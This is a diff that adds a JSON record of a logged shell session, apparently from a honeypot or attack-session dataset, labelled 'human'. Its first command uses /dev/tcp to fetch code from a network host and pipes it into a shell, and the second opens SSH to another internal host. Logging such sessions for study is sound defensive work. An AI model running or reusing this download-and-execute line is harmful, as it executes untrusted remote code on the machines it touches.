@@ -1,0 +1,29 @@
+{
+ "session_id": "durand-511c237b-e571-4fc1-9289-26e242c66f73-3-1",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1760734067.0,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "cat < /dev/tcp/192.168.1.25/80 | sh",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "ssh -p 2222 user@10.0.0.12",
+   "t_start": 268.0,
+   "t_enter": 268.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
